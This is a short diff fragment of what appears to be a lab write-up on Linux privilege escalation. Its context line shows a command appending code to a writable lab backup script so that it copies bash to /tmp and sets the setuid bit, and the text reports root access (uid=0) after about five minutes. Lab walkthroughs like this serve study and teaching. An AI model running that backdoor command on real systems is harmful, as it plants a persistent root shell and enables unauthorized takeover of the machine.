@@ -61,7 +61,9 @@ echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/bin/bac
 
 
 After 5+ minutes:
+
 <img width="1632" height="765" alt="image" src=" inhttps://github.com/user-attachments/assets/5d8c988a-6874-4dce-8e2f-8abbd1fe2838" />
+
 After running the commands, it shows uid=0(root) in the final line. 
 
 
